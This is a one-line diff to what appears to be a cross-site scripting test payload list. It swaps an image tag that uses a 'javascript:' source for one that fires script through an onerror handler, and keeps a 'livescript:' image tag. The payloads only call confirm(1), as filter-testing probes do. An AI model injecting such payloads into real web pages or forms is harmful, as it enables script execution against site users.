@@ -1,1 +1,1 @@
-<img border="0" src="javascript:confirm(1)" width="50" height="50"><IMG SRC="livescript:[code]">
+<img border="0" src="x" onerror=confirm(1)" width="50" height="50"><IMG SRC="livescript:[code]">
